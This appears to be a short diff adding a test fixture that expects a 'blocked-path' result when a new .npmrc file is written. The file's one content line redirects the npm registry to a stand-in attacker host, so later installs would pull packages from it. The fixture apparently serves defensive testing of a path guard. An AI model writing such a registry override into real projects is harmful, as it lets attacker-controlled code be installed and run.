@@ -1,0 +1,5 @@
+EXPECT: blocked-path
+NEW FILE: .npmrc
+<<<<<<< CONTENT
+registry=https://registry.attacker.example/
+>>>>>>> END
